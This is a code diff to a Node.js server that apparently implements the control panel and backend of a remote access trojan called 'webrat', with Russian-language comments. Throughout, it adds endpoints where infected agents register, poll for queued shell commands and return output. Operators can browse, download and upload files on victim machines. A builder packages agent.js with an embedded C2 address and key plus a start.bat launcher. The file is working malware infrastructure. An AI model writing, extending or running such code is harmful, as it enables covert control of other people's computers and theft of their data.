@@ -3,6 +3,7 @@ const http = require('node:http');
 const fs = require('node:fs');
 const path = require('node:path');
 const crypto = require('node:crypto');
+const { zip } = require('./zip');
 const db = require('./db');
 const auth = require('./auth');
 const pages = require('./pages');
@@ -10,18 +11,20 @@ const pages = require('./pages');
 const PORT = Number(process.env.PORT) || 3000;
 const KEY = process.env.ACTIVATION_KEY || '123';
 const ROOT = __dirname;
+const ONLINE_MS = 15000;
+const MAX_BODY = 12 * 1024 * 1024;
+
+const CLIENTS = new Map();
+const BUILDS = new Map();
+
 const TYPES = {
   '.css': 'text/css; charset=utf-8',
   '.js': 'text/javascript; charset=utf-8',
   '.ico': 'image/x-icon',
   '.png': 'image/png',
   '.svg': 'image/svg+xml',
-  '.woff2': 'font/woff2',
   '.json': 'application/json; charset=utf-8'
 };
-
-const CLIENTS = [];
-const DEMO = { id: 'demo', host: 'DEMO-PC', os: 'win 11 x64', ip: '127.0.0.1', geo: '— —', status: 'off' };
 
 function getCookie(req, name) {
   for (const part of (req.headers.cookie || '').split(';')) {
@@ -44,20 +47,29 @@ function html(res, code, body, headers = {}) {
   res.end(body);
 }
 
+function json(res, code, obj) {
+  res.writeHead(code, { 'Content-Type': 'application/json; charset=utf-8', 'Cache-Control': 'no-store' });
+  res.end(JSON.stringify(obj));
+}
+
 function redirect(res, to, headers = {}) {
   res.writeHead(303, { Location: to, ...headers });
   res.end();
 }
 
-function readBody(req) {
+function readRaw(req, limit = MAX_BODY) {
   return new Promise((resolve) => {
-    let raw = '';
-    req.on('data', (c) => { raw += c; if (raw.length > 1e6) req.destroy(); });
-    req.on('end', () => {
-      try { resolve(JSON.parse(raw)); }
-      catch { resolve(Object.fromEntries(new URLSearchParams(raw))); }
-    });
+    const chunks = [];
+    let size = 0;
+    req.on('data', (c) => { size += c.length; if (size > limit) { req.destroy(); return; } chunks.push(c); });
+    req.on('end', () => resolve(Buffer.concat(chunks)));
   });
+}
+
+async function readBody(req, limit) {
+  const raw = (await readRaw(req, limit)).toString('utf8');
+  try { return JSON.parse(raw); }
+  catch { return Object.fromEntries(new URLSearchParams(raw)); }
 }
 
 function notFound(res) {
@@ -75,16 +87,88 @@ function serveStatic(res, p) {
 }
 
 const STATIC_EXT = new Set(Object.keys(TYPES));
+const clientIp = (req) => String(req.headers['x-forwarded-for'] || '').split(',')[0].trim() || '—';
+
+function view(c) {
+  const on = Date.now() - c.last < ONLINE_MS;
+  return { id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag, build: c.build, status: on ? 'on' : 'off', last: c.last };
+}
+
+function queue(id, type, arg, data) {
+  const c = CLIENTS.get(id);
+  if (!c) return null;
+  const cid = crypto.randomBytes(6).toString('hex');
+  c.queue.push({ cid, type, arg, data });
+  return cid;
+}
+
+function waitOut(c, cid, ms = 25000) {
+  return new Promise((resolve) => {
+    const t0 = Date.now();
+    const tick = () => {
+      const r = c.out.get(cid);
+      if (r) { c.out.delete(cid); return resolve(r); }
+      if (Date.now() - t0 > ms) return resolve({ ok: false, data: 'таймаут ответа' });
+      setTimeout(tick, 200);
+    };
+    tick();
+  });
+}
+
+const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
 
 const server = http.createServer(async (req, res) => {
   const url = new URL(req.url, `http://${req.headers.host || 'localhost'}`);
   const p = url.pathname;
+  const seg = p.split('/').filter(Boolean);
   const user = currentUser(req);
 
   if (p === '/healthz') { res.writeHead(200, { 'Content-Type': 'text/plain' }); return res.end('ok'); }
-
   if (req.method === 'GET' && STATIC_EXT.has(path.extname(p))) return serveStatic(res, p);
 
+  // ---- агент ----
+  if (p.startsWith('/api/agent/') && req.method === 'POST') {
+    if (req.headers['x-key'] !== KEY) return json(res, 401, { error: 'key' });
+
+    if (p === '/api/agent/register') {
+      const b = await readBody(req);
+      const id = String(b.id || '').slice(0, 64) || crypto.randomBytes(8).toString('hex');
+      const c = CLIENTS.get(id) || { id, first: Date.now(), queue: [], out: new Map() };
+      Object.assign(c, {
+        host: String(b.host || '?').slice(0, 64),
+        os: String(b.os || '?').slice(0, 64),
+        user: String(b.user || '?').slice(0, 64),
+        tag: String(b.tag || '').slice(0, 32),
+        build: String(b.build || '').slice(0, 32),
+        ip: clientIp(req),
+        last: Date.now()
+      });
+      CLIENTS.set(id, c);
+      return json(res, 200, { id });
+    }
+
+    if (p === '/api/agent/poll') {
+      const b = await readBody(req);
+      const c = CLIENTS.get(String(b.id || ''));
+      if (!c) return json(res, 404, { error: 'unknown' });
+      c.last = Date.now();
+      return json(res, 200, { commands: c.queue.splice(0, 5) });
+    }
+
+    if (p === '/api/agent/result') {
+      const b = await readBody(req, MAX_BODY);
+      const c = CLIENTS.get(String(b.id || ''));
+      if (!c) return json(res, 404, {});
+      c.last = Date.now();
+      c.out.set(String(b.cid), { ok: !!b.ok, data: String(b.data || '') });
+      while (c.out.size > 60) c.out.delete(c.out.keys().next().value);
+      return json(res, 200, { ok: true });
+    }
+
+    return json(res, 404, {});
+  }
+
+  // ---- панель ----
   if (p === '/' && req.method === 'GET') return redirect(res, user ? '/app' : '/login');
 
   if (p === '/login' && req.method === 'GET') return html(res, 200, pages.authPage('login'));
@@ -124,19 +208,111 @@ const server = http.createServer(async (req, res) => {
   }
 
   if (p === '/api/clients' && req.method === 'GET') {
-    if (!user) { res.writeHead(401); return res.end('{"error":"auth"}'); }
-    res.writeHead(200, { 'Content-Type': 'application/json; charset=utf-8', 'Cache-Control': 'no-store' });
-    return res.end(JSON.stringify(CLIENTS));
+    if (!user) return json(res, 401, { error: 'auth' });
+    return json(res, 200, [...CLIENTS.values()].map(view));
+  }
+
+  if (seg[0] === 'api' && seg[1] === 'clients' && seg[2]) {
+    if (!user) return json(res, 401, { error: 'auth' });
+    const c = CLIENTS.get(seg[2]);
+    const action = seg[3];
+
+    if (action === 'cmd' && req.method === 'POST') {
+      if (!c) return json(res, 404, { error: 'клиент не найден' });
+      const b = await readBody(req, MAX_BODY);
+      const cid = queue(c.id, String(b.type || 'shell'), String(b.arg || ''), b.data);
+      const out = await waitOut(c, cid);
+      return json(res, 200, out);
+    }
+
+    if (action === 'kill' && req.method === 'POST') {
+      if (!c) return json(res, 404, { error: 'нет' });
+      CLIENTS.delete(c.id);
+      return json(res, 200, { ok: true });
+    }
+
+    if (action === 'files' && req.method === 'GET') {
+      if (!c) return json(res, 404, { error: 'клиент не найден' });
+      const cid = queue(c.id, 'ls', url.searchParams.get('path') || '');
+      const out = await waitOut(c, cid);
+      let list = [];
+      try { list = JSON.parse(out.data); } catch {}
+      return json(res, 200, { ok: out.ok, error: out.ok ? null : out.data, path: url.searchParams.get('path') || '', items: list });
+    }
+
+    if (action === 'file' && req.method === 'GET') {
+      if (!c) return notFound(res);
+      const target = url.searchParams.get('path') || '';
+      const cid = queue(c.id, 'dl', target);
+      const out = await waitOut(c, cid);
+      if (!out.ok || !out.data || out.data === '__too_big__') return json(res, 400, { error: out.data || 'не прочитано' });
+      const buf = Buffer.from(out.data, 'base64');
+      res.writeHead(200, {
+        'Content-Type': 'application/octet-stream',
+        'Content-Length': buf.length,
+        'Content-Disposition': `attachment; filename="${encodeURIComponent(path.basename(target) || 'file')}"`
+      });
+      return res.end(buf);
+    }
+
+    if (action === 'file' && req.method === 'POST') {
+      if (!c) return json(res, 404, { error: 'клиент не найден' });
+      const target = url.searchParams.get('path') || '';
+      const raw = await readRaw(req);
+      const cid = queue(c.id, 'up', target, raw.toString('base64'));
+      const out = await waitOut(c, cid);
+      return json(res, 200, out);
+    }
+  }
+
+  if (p === '/api/build' && req.method === 'POST') {
+    if (!user) return json(res, 401, { error: 'auth' });
+    const b = await readBody(req);
+    const id = crypto.randomBytes(4).toString('hex');
+    const name = safeName(b.name) || `build_${id}`;
+    const c2 = String(b.c2 || '').trim().replace(/\/+$/, '') || `https://${req.headers.host}`;
+    const features = Array.isArray(b.features) ? b.features.map((f) => safeName(f)).filter(Boolean) : [];
+
+    const src = fs.readFileSync(path.join(ROOT, 'agent.js'), 'utf8')
+      .replaceAll('__C2__', c2)
+      .replaceAll('__KEY__', KEY)
+      .replaceAll('__TAG__', safeName(b.tag) || 'default')
+      .replaceAll('__BUILD__', name)
+      .replaceAll('__FEATURES__', JSON.stringify(features));
+
+    const archive = zip([
+      { name: `${name}/agent.js`, data: src },
+      { name: `${name}/config.json`, data: JSON.stringify({ c2, tag: safeName(b.tag) || 'default', build: name, features }, null, 2) },
+      { name: `${name}/start.bat`, data: '@echo off\r\nnode "%~dp0agent.js"\r\npause\r\n' },
+      { name: `${name}/README.txt`, data: `webrat build ${name}\nc2: ${c2}\nтег: ${safeName(b.tag) || 'default'}\nфункции: ${features.join(', ') || '—'}\n\nзапуск: установи Node.js 20+, затем start.bat\n` }
+    ]);
+
+    for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
+    BUILDS.set(id, { zip: archive, file: `${name}.zip`, at: Date.now() });
+
+    return json(res, 200, { id, file: `${name}.zip`, size: archive.length, url: `/download/${id}` });
+  }
+
+  if (p.startsWith('/download/') && req.method === 'GET') {
+    if (!user) return redirect(res, '/login');
+    const b = BUILDS.get(p.slice('/download/'.length));
+    if (!b) return notFound(res);
+    res.writeHead(200, {
+      'Content-Type': 'application/zip',
+      'Content-Length': b.zip.length,
+      'Content-Disposition': `attachment; filename="${b.file}"`
+    });
+    return res.end(b.zip);
   }
 
   if (p === '/app' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.appPage(user));
+    return html(res, 200, pages.appPage(user, [...CLIENTS.values()].map(view)));
   }
 
   if (p === '/app/builder' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.builderPage(user));
+    return html(res, 200, pages.builderPage(user, `https://${req.headers.host}`));
   }
 
   if (p === '/app/settings' && req.method === 'GET') {
@@ -146,10 +322,11 @@ const server = http.createServer(async (req, res) => {
 
   if (p.startsWith('/app/client/') && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    const id = p.slice('/app/client/'.length);
-    const client = id === 'demo' ? DEMO : CLIENTS.find((c) => c.id === id);
-    if (!client) return notFound(res);
-    return html(res, 200, pages.clientPage(user, client, url.searchParams.get('tab') === 'fm' ? 'fm' : 'rd'));
+    const id = decodeURIComponent(p.slice('/app/client/'.length));
+    const c = CLIENTS.get(id);
+    if (!c) return notFound(res);
+    const tab = ['rd', 'fm', 'sh'].includes(url.searchParams.get('tab')) ? url.searchParams.get('tab') : 'rd';
+    return html(res, 200, pages.clientPage(user, view(c), tab));
   }
 
   return notFound(res);
